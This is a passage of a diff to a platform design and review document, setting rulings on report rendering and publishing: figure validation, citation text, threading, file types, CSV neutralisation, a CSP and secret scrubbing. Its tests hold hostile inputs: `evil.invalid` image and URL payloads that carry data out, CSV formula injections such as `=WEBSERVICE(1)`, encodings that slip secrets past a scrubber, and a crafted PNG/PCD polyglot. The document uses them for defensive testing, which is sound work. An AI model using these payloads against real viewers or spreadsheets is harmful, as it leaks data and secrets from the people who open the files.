+      `png_ok` refuses, each publish an HTML holding `[figure unavailable]` and name `figure_unavailable` (O3).
+
+18. **The probes' bytecode stays** (OQ8). The check's two `python -I` probes wrote .pyc files under the shared venv's
+    site-packages (`-I` ignores `PYTHONDONTWRITEBYTECODE`). Both reviews: leave them; Python checks a .pyc against its source
+    before use. The lead may remove them when no process uses the venv.
+
+19. **The Sources list prints a ref only when the platform checked what it points at** (N1, R1; major). Binds M5-5
+    (`render/markup.py`). Amends ruling 4's per-source text and 8.3's Sources bullet (M5a.md:836-841).
+    - `CLAIM_SOURCE` allows any text after `#` and after `evidence:<sha>:` (plan/ir.py:51); an unresolved source keeps its ref
+      as written (runtime.py:2139-2140); a claim is kept when one source resolves (:2109-2117); a body written with
+      `artifact.write` resolves with a model-chosen pointer. So a ref can carry numbers or a URL that no matcher sees. None of
+      the three shipped reporter steps runs `report.citations_resolve` (stats/ab_test.md:142-146; R1's reading of the other
+      two).
+    - Confirmed by the lead. Per source of a claim of `verify`, in order:
+      - `value` set: its `ref`, then `jcs(value)` (ruling 4);
+      - `value` None and `quote` set (a resolved evidence source, ruling 3): `evidence:<sha256>`, then `not computed` (ruling
+        4); never its item id, and never the quote. The item id is free text (`evidence:<64 hex>:.+`, plan/ir.py:51), resolution
+        checks only that a bundle item has that id and is not `generated` (runtime.py:2222-2241), a cell can collect an
+        `evidence.json` (tools/sandbox_tools.py:99), and while B-95 is open a relaying tool step can pass an agent-made bundle
+        (R2-5). This holds until M6's contract (B-95) settles who makes bundles and the item-id grammar;
+      - any other source: the fixed text `source unresolved` when its `sha256` is None, else `source not computed`, and never
+        its `ref`.
+    - `<name>_verify` keeps the raw ref for M7.
+    - Tests: a claim with one computed source and one unresolved source whose ref ends `#/x the true lift was 7319.8642
+      https://evil.invalid/?v=0.6912` renders the computed ref and value and `source unresolved`, and the HTML holds neither
+      7319.8642 nor `evil`; an `artifact.write` source renders `source not computed`; a resolved evidence item whose id is
+      `7319.8642 https://evil.invalid/` renders `evidence:<sha256>` and `not computed`, and the HTML holds neither (R2-5).
+
+20. **A figure is a capped PNG before any library parses it** (N2, R1, and S1, R2, merged by the lead; major). Binds the lead
+    (the S2 commit defines the check), M5-5 (`render/pdf.py` calls it) and M5-11 (calls it at publish at T2, through the lead's
+    next M5b revision). Amends 8.3's `to_pdf` (M5a.md:827-829).
+    - Figure bytes are cell output parsed inside the orchestrator, which holds the provider keys, and a collect's media type is
+      free text (tools/sandbox_tools.py:104-108). xhtml2pdf sends bytes that may be SVG (a `<` after white space or a
+      byte-order mark, the gzip magic, or a media type naming svg) to svglib and lxml, and any other bytes to Pillow with every
+      format plugin (xhtml2pdf_reportlab.py:959-973, :1049-1055, :808-839; R2's probe: `svg2rlg` ran on SVG bytes served as a
+      figure). A policy built by hand has no pixel limit (config/resources.py:198); Pillow refuses only above about 179 million
+      pixels (xhtml2pdf_reportlab.py:813-814); an image the policy refuses vanishes with `err` 0 (R2's probe). An OOM kill never
+      commits the publish row, so every restart retries it, with no banner (R1's reading).
+    - The rule (the lead's ruling): `png_ok(data: bytes) -> bool` is true when the data starts with the 8-byte PNG signature,
+      bytes 12-16 are `b"IHDR"`, width and height (big-endian at bytes 16-24) are each at least 1, and their product is at most
+      `FIGURE_MAX_PIXELS`. It reads those 24 bytes only. It runs on every figure before any library parses it: in `to_pdf` on
+      every `figures` value before `pisaDocument` (the first failure raises `RenderError("figure_invalid")`, ruling 5), and at
+      publish (ruling 23: a figure that fails is not published).
+    - In `to_pdf`, after `png_ok` and before `pisaDocument`, `PIL.Image.open(io.BytesIO(data), formats=["PNG"])` must succeed
+      for every figure, else `RenderError("figure_invalid")` (R2-3). It reads the chunks up to the first IDAT and decodes no
+      pixels. `png_ok` alone does not keep Pillow to its PNG plugin: xhtml2pdf opens with every plugin (`PILImage.open(fp)`,
+      xhtml2pdf_reportlab.py:839), and a file that passes `png_ok` but that the PNG plugin refuses at open (a zeroed IHDR CRC)
+      falls through to the plugins with no accept test; padded with `PCD_` at offset 2048 it opened as PCD 768 x 512, and the
+      PNG-only open refused it (R2's probe and this revision's, Pillow 13.0.0). A file the PNG-only open accepts is then opened
+      by PNG in xhtml2pdf too, because `open` tries plugins in registration order and every in-memory open runs `preinit` (BMP,
+      GIF, JPEG, PPM, PNG) before `init` registers the rest (PIL/Image.py:408-411, :430-472, :475-495, :3643-3720). Only an
+      open by a file name whose extension names another plugin, or a direct plugin import, comes first; neither the platform's
+      src nor the four render libraries does either (grep).
+    - One definition. `png_ok` and `FIGURE_MAX_PIXELS` live in `src/ds_agents/artifacts/media.py`, the live fix's module on
+      `milestone/M0` (with `published_as` and `NOTEBOOK_MEDIA`, ruling 23), which imports only the standard library (F7,
+      C5). `render/pdf.py` imports `png_ok` from it (ruling 11, R1-10). They cannot
+      live in `render/pdf.py`: `milestone/M0` has none of the render libraries (its pyproject.toml lacks M5's four
+      dependencies).
+    - `FIGURE_MAX_PIXELS = 16_777_216` (4096 x 4096). Why, against the orchestrator's `mem_limit: 2g` (compose.yaml:82):
+      - One figure is decoded at a time. One render runs at a time in a process (`_RENDER_LOCK`, document.py:317-325), and a
+        figure is decoded when its flowable is built, to read its size (xhtml2pdf_reportlab.py:1016-1018, through `_decode`,
+        :765-772, :794-806), and again when it is drawn (:1104-1112); each copy is dropped before the next.
+      - Measured on this PC (Windows, the venv's versions; a thread sampled the process's private commit while `pisaDocument`
+        drew the figure through ruling 1's gate and policy): random RGBA pixels peaked at about 50 bytes per pixel above the
+        base (49.0 at 1500 x 1500, 50.7 at 1000 x 1000), random RGB at 38.6, random LA at 20.8, and a chart-like or a flat RGBA
+        figure at 9.8 and 14.7. Three random 1000 x 1000 RGBA figures peaked at 50.9 MB above the base, one at 52.0 MB: the
+        peak does not add up across figures.
+      - By reading, the copies behind the 50: Pillow's decoded image; xhtml2pdf's RGBA and RGB conversions, alpha band and
+        `tobytes` (xhtml2pdf_reportlab.py:887-904); reportlab's concatenation for its image digest (pdfgen/canvas.py:984-992);
+        its zlib and ASCII85 streams (pdfbase/pdfdoc.py:2198-2203; `useA85 = 1`, rl_settings.py:86); then the written PDF and
+        the bytes `to_pdf` returns. Random pixels do not compress, so every stream copy is full size; a chart's are small (the
+        1500 x 1500 random RGBA figure's PDF was 11,255,517 bytes, the chart's 361,098).
+      - At the cap the worst case is about 0.8 GiB (50 x 16,777,216 = 838,860,800 bytes), which leaves more than half of the
+        2 GiB to the rest of the process; a chart-like figure at the cap costs about 0.15 to 0.25 GiB. `server()`'s
+        25,000,000 (config/resources.py:228) would put the worst case near 1.2 GiB, over half; its comment counts only the
+        decoded RGBA copy ("100 MB", :226-227).
+      - The worst case needs incompressible pixels: a PNG of about 4 bytes per pixel (67 MB at the cap), which a collect allows
+        (`COLLECT_ASK_BYTES = 268_435_456`, tools/sandbox_tools.py:72, :700).
+      - The cap allows a figure saved at 300 dpi up to 13.6 x 13.6 inches, or 16 x 9 inches (4800 x 2700 pixels).
+      - It does not bound the number of figures (a named residual, M5-11).
+    - Ruling 1's policy keeps `server()`'s own pixel limit: `png_ok` runs first and every other URI is `"data:,"`, so that
+      limit never decides.
+    - The decode still runs in the orchestrator; a sandboxed renderer is a named residual. `png_ok` and the PNG-only open
+      narrow what reaches Pillow to its PNG plugin (R2-3); Pillow's own decoders are not assessed (R2).
+    - Tests:
+      - (the S2 commit) `png_ok` is true for a 1 x 1 and a 4096 x 4096 header, and false for 4096 x 4097, a zero width, SVG
+        bytes, JPEG bytes, 23 bytes of a valid head, and a 33-byte head declaring 50,000 x 50,000;
+      - (M5-5, `tests/render/test_pdf.py`) SVG bytes, JPEG bytes and a PNG head declaring 6000 x 6000 with an empty IDAT each
+        raise `RenderError("figure_invalid")` while `pisaDocument` and `svg2rlg` are patched to raise `AssertionError`, so
+        neither runs; so does a 4 x 4 PNG with its IHDR CRC zeroed and `PCD_` at offset 2048 (R2-3); a 4 x 4 PNG renders with
+        one image.
+
+21. **Report parses and renders run off the event loop; no parser instance is shared, and mdurl's caches are filled first**
+    (N3, R1; minor). Binds M5-11 (through the lead's next M5b revision), M5-5 (`render/markup.py` and `agents/reporter.py`),
+    M5-2 (`checks/claims.py` and `checks/runner.py`: its merge and its follow-up commit, items 2 and 3 of the routing's list)
+    and M5-4 (from this revision). Amends 8.3's "pure" (M5a.md:815) and ruling 16's `REPORT_PARSER`.
+    - A 118,937-character report (a 4,000-row table) took 21.3 s in `pisaDocument` (R1's probe). The publisher shares the
+      orchestrator's one loop with the worker, the pump, the probes and the heartbeat (orchestrator.py:452-455).
+    - Confirmed by the lead: M5-11's publisher calls `to_html` and `to_pdf` through `asyncio.to_thread`, as it already does for
+      file writes (publisher.py:582, :599). 8.3 states that `to_pdf` is CPU-bound and safe in a worker thread: xhtml2pdf runs
+      one render at a time on its lock (xhtml2pdf/document.py:317-325), keeps the active policy per thread
+      (config/resources.py:407-421), and the invariant is set once at import (ruling 10).
+    - `report.render` computes its answer (`strip_urls`, `number_tokens` and `match_numbers`, ruling 6) through
+      `asyncio.to_thread` (R1-8). The runtime awaits a tool on that one loop (runtime.py:1751), `RenderArgs` allows 200,000
+      characters (M5a.md:808), and two parses of 200,000 `[` take about 9 s here (ruling 16), which would stall the worker,
+      the pump, the probes and the heartbeat; runtime.py:2695 already moves a blocking call off the loop so. The lease is a
+      session advisory lock (substrate_reconciler.py:17-20): a stall delays the probes but loses no lease.
+    - **Every caller that parses or matches a whole report does so in a thread** (F4, the lead's ruling): a report written
+      with `artifact.write` has no 200,000 cap (`WriteArgs.text`, tools/builtin.py:94-98), and runtime.py:2695 is the
+      runtime's only `asyncio.to_thread` at 5f2a741. Each owner calls through `asyncio.to_thread`:
+      - M5-2: `CheckRunner.run` (async, `runtime.StepChecks`, runtime.py:338-341; M5a.md:4800) for `report.numbers_traced`'s
+        `strip_urls`, `number_tokens` and `match_numbers` over each `report.md` text; owner M5-2's builder, in the follow-up
+        commit on `m5/2` (the routing's list, item 3);
+      - M5-4: `GroundingPass.run` for 11.3 step 1's `match_numbers` (M5a.md:1169); owner M5-4, from this revision;
+      - M5-11: the publisher for `strip_urls`, the card's marker (ruling 25, 5R1), `unavailable_figures`, `to_html`,
+        `visible_text`, `markup_text` and `to_pdf` (above); owner M5-11, through the lead's next M5b revision;
+      - M5-5: `report.render`'s answer (above).
+    - The thread rule, read in markdown-it-py 4.3.0. `MarkdownIt.parse` builds its state per call (main.py:255-276), but each
+      rule chain is compiled lazily on first use and then shared: `Ruler.getRules` compiles when `__cache__` is None
+      (ruler.py:262-274), and `__compile__` publishes an empty dict before it fills it (ruler.py:91-108; the assignment at
+      :100). A second thread that calls `getRules` in that window gets an empty or partial chain (`.get(chainName, []) or []`,
+      :274), so its parse runs without some rules and gives other tokens, with no error. `enable` resets the cache
+      (:214-215), so an instance built and enabled at import stays uncompiled until its first parse (run: `__cache__` is None
+      after `.enable("table")`, and holds five chains after one parse). `MarkdownIt.parse` is therefore not shown safe for
+      concurrent calls on one instance.
+    - So, by the lead's rule, each call uses its own instance and `REPORT_PARSER` stays the options' single definition, as
+      data: `report_parser(*, html: bool = False) -> MarkdownIt` in `checks/claims.py` builds a new instance from
+      `REPORT_PARSER` on each call (ruling 16). No module keeps a `MarkdownIt` at module level. A build took about 0.16 ms, and
+      a build plus a short parse about 0.6 ms (run, 200 times each).
+    - **mdurl's caches are shared by every instance** (F3). markdown-it-py normalises every link, image and autolink target
+      through mdurl (markdown_it/common/normalize_url.py:38, :43-48, :76), and mdurl 0.1.2 fills two module caches lazily,
+      each list published before it is filled: `get_encode_cache` at _encode.py:22, filled at :24-34; `get_decode_cache` at
+      _decode.py:18, filled at :20-26. A parse that reads a list being filled raises `IndexError` (_encode.py:66) or
+      mis-encodes a target, which `strip_urls` and `sanitize` then refuse. This round's probe (two threads released together,
+      each with its own instance, both caches cleared before each round, a 1 us switch interval): 241 of 3,000 parses wrong
+      or raising; with both caches filled before each round, none. markdown-it-py uses two keys only, `encode`'s default
+      exclude and `DECODE_DEFAULT_CHARS + "%"` (after the probe the caches held those two), and once a key's list is full,
+      later calls only read it (_encode.py:18-19, _decode.py:14-15). The other shared writes on the path change no result:
+      mdurl's `HOSTLESS_PROTOCOL` and `SLASHED_PROTOCOL` are `defaultdict(bool)` (_parse.py:80-101), so an unknown scheme
+      inserts the `False` every reader gets anyway, and `_default_terminator_re` is a `functools.cache` of one fixed pattern
+      (parser_inline.py:56).
+    - So `checks/claims.py` fills both at import, at module level: `mdurl.encode("")` and `mdurl.decode("",
+      mdurl.DECODE_DEFAULT_CHARS + "%")` (the lead's first option). Module code runs once, under the import system's module
+      lock, so a thread that imports `checks.claims` to reach `report_parser` waits until both are full. A lock around every
+      parse (the lead's second option) is not taken: it would serialise every report parse in the process (one
+      200,000-character `[` parse takes about 4.6 s) and guard nothing more, since both rely on no other module parsing
+      Markdown first; no module under src/ imports markdown_it or mdurl at 5f2a741 (grep), and rulings 11 and 16 keep it so.
+      Each distinct scheme a parse meets stays a key of both `defaultdict`s for the life of the process (this round's probe:
+      1,000 schemes, 1,000 keys each): a named residual, not a thread hazard.
+    - Tests: (M5-11) during a publish whose fake `to_pdf` sleeps in its thread, a concurrent task still runs; (M5-2)
+      `report_parser()` returns a new instance on each call, and `report_parser(html=True)` differs only in `options["html"]`;
+      (M5-2, in a fresh interpreter) importing `ds_agents.checks.claims` leaves both keys of mdurl 0.1.2's `encode_cache` and
+      `decode_cache` with 128 entries, and then eight threads released together, with `sys.setswitchinterval(1e-6)`, each
+      parse `x [a](#claim-g) ![f](art://p/r/s/fig) <https://a.invalid/x%3By>` once through `report_parser()`, and all give the
+      single-thread targets; (M5-2, M5-4) while the call, patched to sleep, runs in its thread, a concurrent task still runs;
+      (M5-5) `render/markup.py` holds no `MarkdownIt` instance among its module globals, and while `report.render`'s analysis,
+      patched to sleep, runs in its thread, a concurrent task still runs (R1-8).
+
+22. **`report.render` is served in production from M5-5's merge** (N4, R1; minor). Binds M5-5 (by hand-over) and M5-11.
+    Amends M5b.md:123-125 (who adds the call) and ruling 7.
+    - `production_deps` registers only `sandbox.exec` and `profiler.profile` (orchestrator.py:261-263), an unregistered tool
+      answers `not_implemented` (tools/registry.py:190-192), and `report.render` is the reporter's only writer
+      (stats/ab_test.md:140, a stable T1 cookbook, :6-7). So the stable T1 reporter steps cannot write their report on the
+      owner's stack today, as on `milestone/M0`.
+    - Confirmed by the lead: M5-5 takes, by hand-over, the tuple `("report.render", reporter.register)` in `production_deps`'
+      loop (orchestrator.py:261), guarded by `implementation(name) is None` like the other two (:261-263), and the local import
+      it needs, `from ds_agents.agents import reporter`, beside :256-259's. M5-11 keeps both lines.
+    - Test (`tests/agents/test_reporter.py`, the registry isolated as `fresh_tools` does and `report.render` removed from the
+      copy): `production_deps(catalogue=SimpleNamespace(cookbooks={}))` leaves `implementation("report.render")` set.
+    - By the same hand-over, M5-5 adds one isolation line to the `wired` fixture (tests/engine/test_cli_replay.py:110), with
+      its import, as test_cli_replay_m4b.py:32 and :93 do: `from ds_agents.tools import registry as tools` and
+      `monkeypatch.setattr(tools, "_IMPLS", dict(tools._IMPLS))` (R1-4). The replay's audit calls `production_deps`
+      (cli_replay.py:140); neither `wired` nor `record_intake_t0_run` (test_cli_replay_m4b.py:111-142) isolates the registry,
+      and no autouse fixture does (tests/conftest.py:13, :108); tests/engine is collected before tests/tools. With the new
+      tuple a real `report.render` would stay registered, and tests/tools/test_registry.py:178, which registers one into the
+      `impls` copy of the global table (:32-36), would raise "already registered" (tools/registry.py:156-157). Ruling 7's
+      isolation covers M5-5's own tests only. Acceptance: the hermetic suite is green in default order.
+
+23. **A published file's extension and media type come from its kind** (S2, R2; major; live at T1 now). Binds the lead (a
+    security commit on `milestone/M0`) and M5-11 (at T2, through the lead's next M5b revision). Amends M4b.md:600 ("the
+    extension from `media_type`") and M5b 6.3.
+    - The publisher names a deliverable by its registered media type (publisher.py:539, :548-549; :78-80 maps `text/html` to
+      `.html` and `image/svg+xml` to `.svg`) and sends that type to Telegram unless the run is `local_only` (:607, :615-619). A
+      cell chooses the media type of every file it collects (tools/sandbox_tools.py:104-108, :725-729), and `artifact.write`
+      takes any `media_type` too (tools/builtin.py:94-98). So a `report.md` registered as `text/html` is published as
+      `<name>.html` with the model's raw content, T1 runs no `strip_urls`, and a remote `img` in it can carry data out when the
+      file is opened. This defeats Revision 9's rule that only the renderer writes HTML (M5a.md:1731-1732). On `milestone/M0`
+      publisher.py is the same file and `Collect.kind` is the open `ArtifactKind` (Revision 9's `CollectKind` is on the train
+      only), so the table keys on the plan's declared kind (`contract.kind`, publisher.py:505), never on a collect's.
+    - Two more published files carry markup that a model or a cell chose (R2-2): T1's report `.md`, `block` plus the
+      `trace_numbers` text with raw HTML kept and URLs left whole (publisher.py:541-547; artifacts/numbers.py:17, :64), and the
+      platform notebook, whose cell outputs keep every `text/*` bundle key (kernel_agent/outputs.py:174-175; M4a.md:512-513)
+      and which `build_notebook` copies as they are (artifacts/notebook.py:52-55, :69-72). The publisher writes a notebook for
+      every step with cells under every `data_policy`, `local_only` included (publisher.py:551-560, :579-592), and unless the
+      run is `local_only` sends up to `t1.result_documents_max` files, notebooks after deliverables (:615-620). The model's
+      digest drops those keys (`[mime dropped]`, tools/sandbox_tools.py:640-648), so nothing reviews them. A viewer that
+      renders them and fetches is the egress a kernel does not have (what JupyterLab, VS Code or a phone Markdown app fetches
+      is not verified). On `milestone/M0` publisher.py, notebook.py and outputs.py are equal (`git diff --stat`); the cookbooks
+      are not, but four differ only in their grant lines and versions.
+    - Confirmed by the lead, with the drafted table. One fixed table from kind to extension and media type, never the
+      registered type: the live fix's `published_as(kind, registered)` in `artifacts/media.py` (F7, C5), which replaces `_EXT`
+      and `ext_of` (publisher.py:78-80, :148-150):
+      - `report.md`: `.md`, `text/markdown`;
+      - `figure.png`: `.png`, `image/png`, published only when `png_ok` holds (ruling 20); else not published, with
+        `figure_invalid:<step>.<name>` as a named degradation, event and banner;
+      - `result.json`, `spec.json`, `method_choice.json`, `profile.json`, `evidence.json`: `.json`, `application/json`;
+      - `table.parquet`: `.parquet`, `application/vnd.apache.parquet`;
+      - `notebook.ipynb`: `.ipynb`, `NOTEBOOK_MEDIA` for the platform's own notebook (publisher.py:551-560); a deliverable
+        declared with that kind (bytes a cell or a model wrote) gets `.bin`, `application/octet-stream` (R2-2);
+      - `report.html` and `report.pdf`: a deliverable declared with either kind gets `.bin`, `application/octet-stream`; M5-11
+        writes the renderer's `<name>.html` and `.pdf` outside the deliverable loop (M5b 6.3) (R1-6, R2-4). On the train
+        `ArtifactKind` holds both (plan/ir.py:122-126) and nothing refuses them as declared outputs (a grep of src/ finds them
+        only at plan/ir.py:125 and in the comment at tools/sandbox_tools.py:95), and `artifact.write` fills a declared output
+        with any media type (tools/builtin.py:94-98, :108-120); on `milestone/M0` `ArtifactKind` holds neither (its
+        plan/ir.py:121-125), so this row is live on the train only;
+      - `dataset.tabular`: `.csv` or `.parquet` when registered as `text/csv` or `application/vnd.apache.parquet`, else `.bin`.
+        A published CSV's bytes come from the live fix's CSV rule, a pure standard-library function in `artifacts/media.py`
+        (the lead's rulings on V3 and K3, on 5F2 = 5R4 and on 5C1: the definition the live fix's round 3 builds, with what
+        its next round adds, a NUL byte, the hint's grammar and two opaque hints), so a spreadsheet that opens the file
+        evaluates no formula from a
+        cell's data, some of which fetch (C4: `viz.chart`, a stable T1 cookbook, publishes `chart_data` as a CSV deliverable,
+        cookbooks/viz/chart.md:6-7, :30). The spreadsheet, not the file, decides where a field starts (V3, K3), so the rule
+        reads every split one may pick:
+        - the data must be strict UTF-8, an optional BOM aside, and hold no NUL byte, else the file is published opaque
+          (`.bin`): `published_as` ignores a media type's parameters, so `text/csv; charset=utf-16` would otherwise publish
+          as `.csv` (V3), and a BOM-less UTF-16 or UTF-32 file of ASCII text is valid UTF-8 whose fields start at NULs, so no
+          apostrophe would go in (5F2 = 5R4; the NUL case is the next round's);
+        - the separators are `,`, `;`, a tab and the character a hint names: a first line that starts with `sep=`, in any
+          case, names its fifth character, whatever follows it on that line (the next round's grammar; round 3 reads only a
+          first line of exactly lowercase `sep=` and one character); a hint naming the apostrophe makes the file opaque (the
+          live fix's stricter choice: that separator would split each apostrophe off its formula), and so do a hint naming
+          `=` and a first line of exactly `sep=` before its line end, in any case, which names no fifth character (the
+          lead's ruling on 5C1; the next round's): with `=` as a separator the `=` of `sep=` is one, so the hint's own fifth
+          character is a field start holding `=`, which gets the apostrophe, and the published first line, `sep='=`, names
+          the apostrophe (round 6's probe of the live fix's rule as written at 22:01: `sep==` then `a,=1+1` publishes
+          `sep='=` then `a,'=1+1`, which that hint splits into `a,` and `=1+1`);
+        - a field starts at each line start (after the BOM) and right after each separator character, quotes
+          notwithstanding; at a field start one opening `"` and then any spaces are skipped, and the apostrophe goes there;
+        - a field start gets the apostrophe when its character is `=` or `@`, or `+` or `-` unless its run is plain numbers:
+          after a separator `s` the run is the text up to the next `s` or the line end, matching `N`; at a line start it is
+          the text up to the line end, matching `N(S N?)*`; `N` is `[+-]?(\d+(\.\d*)?|\.\d+)([eE][+-]?\d+)?` and `S` any
+          separator; a `"` makes a run not plain;
+        - a tab or a CR is a separator or a line end, never a trigger.
+        Its published bytes differ from the CAS original only by those apostrophes. Known cost: a line whose first field is a
+        signed number followed by a field that is not a plain number gets the apostrophe on that first field; the CAS
+        original keeps its bytes. V3's apostrophe on the hint line is not taken: the hint's character is a separator instead.
+        M5-11 keeps the rule;
+      - every other kind: `.bin`, `application/octet-stream`.
+    - A published file is registered and sent with its table media type: the live fix registers `<name>_published` with it
+      (at 5f2a741 the cell's `original.media_type`, publisher.py:539, :544), so no later reader of the registry, such as M7's
+      console, finds a cell's `text/html` on a published report (R2-4).
+    - Owners (the lead's ruling): the live fix, the lead's security commit on the live line, `milestone/M0`, deployed on the
+      owner's go (cockpit decision `publisher-hotfix`); M5-11 at T2. It is its own commit, not part of B-89, which stays
+      Revision 16's (after M5-3 merges, before M6). The commit also creates ruling 20's module and amends M4b.md:600. Its
+      round 2, built with its tests, keeps, in each step notebook's `display_data` and `execute_result` outputs, only
+      `text/plain`, `image/png`, `application/json` and `application/vnd.dsa.aggregate+json`, with `metadata` `{}` (in
+      `build_notebook`, artifacts/notebook.py, whose only caller is publisher.py:556; this amends M4b 6.1, and the journal
+      keeps M4a 4.3's copy) (R2-2), and neutralises every published `report.md` (ruling 16); its round 3 adds the CSV rule
+      above (C4, V3, K3) and the redacted send rule (ruling 26), and its next round the CSV rule's two cases (5F2 = 5R4)
+      and its two opaque hints (5C1).
+      M5-11 keeps all of it at T2. The stopgap is with the owner: until the deploy, no `.html` or `.svg` file from the bot is
+      opened, `.ipynb` and `.md` files only as plain text (R2-2), and `.csv` files only as plain text or with formulas off
+      (C4). The deploy closes the `.html`, `.svg` and `.ipynb` deliverables, the notebooks' markup and the `.md` channel for
+      the files published after it, and the deploy that holds the whole CSV rule (round 3 and the next round) closes CSV
+      formulas for the files published after that deploy, so the stopgap ends for those (F7, V5). Files published before
+      keep it, whenever the bot sends them (C3, V5): publishing is write-once, the gateway reads a document from its
+      published path when it sends it (gateway/outbox_consumer.py:8, :323-339), so a file published before the deploy and
+      sent after it carries the old bytes, a sent document stays in the chat, and M4 has published T1 runs on the owner's
+      stack since L-113. The lead's notice at the deploy names the cut-over by run: the first run published after it.
+    - Tests (tests/artifacts/test_publisher.py; M5-11's at T2): a collected `report.md` registered as `text/html` publishes as
+      `<name>.md`, its `TgDocument` says `text/markdown` and `<name>_published` is registered as `text/markdown` (R2-4); a
+      `figure.png` registered as `image/svg+xml` holding SVG is not published and names `figure_invalid`; a PNG figure
+      publishes as `.png`; a journaled output `{text/html: '<img src=https://evil.invalid/x>', text/plain: 'x'}` publishes a
+      notebook that holds neither `evil` nor `text/html`, and a deliverable declared as `notebook.ipynb` publishes as
+      `<name>.bin` (R2-2); a `report.md` holding `<img src=//evil.invalid/x>` and `![a](//evil.invalid/y)` publishes `&lt;img`
+      and `!&#91;a]`, and one holding neither publishes the same bytes as before (ruling 16); (the live fix's round 3) a
+      `dataset.tabular` registered as `text/csv` with the line `=1+1,@a,-x,-2,+3.5` publishes `'=1+1,'@a,'-x,-2,+3.5`, since
+      `-2` and `+3.5` are later fields whose runs are plain numbers; the lines `-2,x` and `+3.5;y`, whose first fields start a
+      line that is not plain numbers, publish `'-2,x` and `'+3.5;y`, and the line `-2,+3.5` keeps its bytes; K3's inputs, a
+      first line `sep=;` then `x;=1+1`, and a BOM before `=1+1,2`, publish `x;'=1+1` and the BOM before `'=1+1,2`; `"=1+1"`
+      publishes `"'=1+1"`; one with a first line `sep=|` publishes `x|'=1+1` for `x|=1+1`; one registered as `text/csv;
+      charset=utf-16` holding UTF-16 with a BOM publishes as `<name>.bin`, and so does one whose first line is `sep='` (the
+      live fix's stricter choice); (the live fix's next round, 5F2 = 5R4 and 5C1) `x,=1+1` in BOM-less UTF-16LE and in
+      BOM-less UTF-16BE each publish as `<name>.bin`; a first line `SEP=|`, and one `sep=| ` with a trailing space, each
+      publish `x|'=1+1` for `x|=1+1`; a first line `sep==` then `a,=1+1`, a first line `SEP==` then `x;=WEBSERVICE(1)`, and
+      a first line of exactly `sep=` each publish as `<name>.bin`; every other byte as stored (C4, V3, K3); (M5-11) a
+      deliverable of kind `report.html`
+      registered as `text/html` publishes as `<name>.bin` with `application/octet-stream` (R1-6, R2-4).
+    - Settled (F1 and O2, the lead's rulings): T1 runs no `strip_urls` for its `.md`; the live fix's neutralisation guards the
+      `.md` at T1, and at T2 M5-11 publishes the neutralisation of `strip_urls`' result (ruling 16).
+
+24. **The wrapper carries a CSP and a referrer policy** (S3, R2; minor). Binds M5-5 (ruling 2's constant). When a browser or
+    Telegram's viewer opens the published HTML, nh3 and `strip_urls` are its only guards against a fetch.
+    - Confirmed by the lead: the head also holds `<meta http-equiv="Content-Security-Policy" content="default-src 'none';
+      img-src 'self'; base-uri 'none'; form-action 'none'">` and `<meta name="referrer" content="no-referrer">`. No
+      `style-src` (R2-7): no document style remains, with no stylesheet (ruling 2), `style` and `link` dropped by nh3 and
+      `text-align` turned into `align` (ruling 9), and `default-src 'none'` covers styles.
+    - Tests: the golden holds both; `to_pdf` renders the wrapper with `err` 0 (R2's probe).
+    - M5b's live row T1 opens the published HTML from the folder and from Telegram on the S21, and the figure must show; if a
+      browser blocks the local figure under `'self'`, the lead names the `img-src` replacement then (a named residual).
+
+25. **Secrets are scrubbed from what `report.render` writes and from every published report, and a rendered report is
+    re-checked** (S4, R2, minor; R2-1, major). Binds M5-5 (ruling 6 and `render/markup.py`), M5-4, the lead (T1) and, through
+    the lead's next M5b revision, M5-11 and M5-12. Nothing between the reporter's text and the deliverable scrubs
+    (`artifact.write` stores text as given, tools/builtin.py:113-120), and B-89 records secret values that JSON escaping hides
+    from prompt scrubbing (M5a.md:4972-4973).
+    - Confirmed by the lead: the body is `scrub_text(markdown)` (redact.py:97-103; `RenderArgs` is already NFC, ruling 6), and
+      the answer reports that body's alias, sha256 and size. The bytes are fixed in the CAS, so `to_html` and `to_pdf` stay
+      pure.
+    - That covers 3 of the 7 shipped `report.md` deliverables (R2-1). Four are written with `artifact.write` or collected from
+      a cell and never pass `report.render` (db/select_engine.md:69-75, math/derive_verify.md:28-35,
+      stats/hypothesis_test.md:74-82, viz/chart.md:55-65); M5b 6.1 and 6.3 render every `report.md` deliverable (M5b.md:178,
+      :222); T1 publishes `block` plus the traced text unscrubbed (publisher.py:428, :542; a grep of publisher.py, numbers.py,
+      store.py and notebook.py finds no scrub). `scrub_text` matches literal values and four patterns (redact.py:97-106), and
+      markdown-it decodes character references and backslash escapes: `&#97;bcdefgh12345678`, `sk\-` plus 40 letters and
+      `&#x73;k-` plus 40 letters pass it unchanged and come out decoded in the sanitised HTML, and `abcd*efgh*12345678`
+      renders as `abcd<em>efgh</em>12345678` (R2's probe and this revision's, with the value `abcdefgh12345678`).
+    - Every report text is scrubbed before anything cuts it, whoever wrote it, so a number cut never splits a secret: at T1
+      the publisher runs `scrub_text` on each `report.md` text before `trace_numbers` (publisher.py:428; the lead's S2 commit
+      or B-89, the lead's choice); at T2 M5-4 runs it on the report text before `match_numbers` (M5a 11.3 steps 1 and 5 cut
+      it first), and M5-11 on each text it passes `strip_urls` (the 6.2 blocks with the base text, and the base text alone
+      for the card, 5R1) and on each text it passes `trace_numbers`.
+    - `render/markup.py` gains `visible_text(html: bytes) -> str`: `html.unescape(nh3.clean(<the UTF-8 text>, tags=set()))`,
+      then the `alt` value of every `img`, each on its own line and decoded the same way (F2). `ALLOWED_ATTRIBUTES` keeps
+      `img alt` (M5a.md:843-844), markdown-it decodes character references in alt text, and stripping the tags drops it: in
+      round 2's probe `Chart: ![&#97;bcd&amp;efgh12345678](art://p/r/s/fig)` rendered with the alt decoded, nh3 0.3.7 kept
+      it, the tags-only formula kept only `Chart:`, and nh3's `attribute_filter` received the decoded value.
+    - `ALLOWED_ATTRIBUTES` gains the key `"*"` with an empty set, so nh3 keeps exactly the listed attributes (O1; amends 8.3's
+      attribute note, M5a.md:843-844). Without it nh3 0.3.7 keeps ammonia's generic `title` and `lang` on every allowed tag
+      under 8.3's own call (`nh3.ALLOWED_ATTRIBUTES` has no `"*"` key, and nh3's docstring makes `"*"` the key for all
+      tags), and markdown-it-py writes a link's or an image's title decoded (helpers/parse_link_title.py:62, :74): a `title`
+      held the decoded value in O1's probe and in round 3's, and with `{"*": set()}` added no `title` or `lang` was left.
+      `alt` and a `#claim-` `href` are then the only free text the sanitiser keeps in an attribute: `src` and every other
+      `href` are figures paths, and `id`, `data-claim`, `class` and `align` are the platform's.
+    - A `#claim-` target is a name, never checked against the step's claims: S1 keeps a target that fully matches
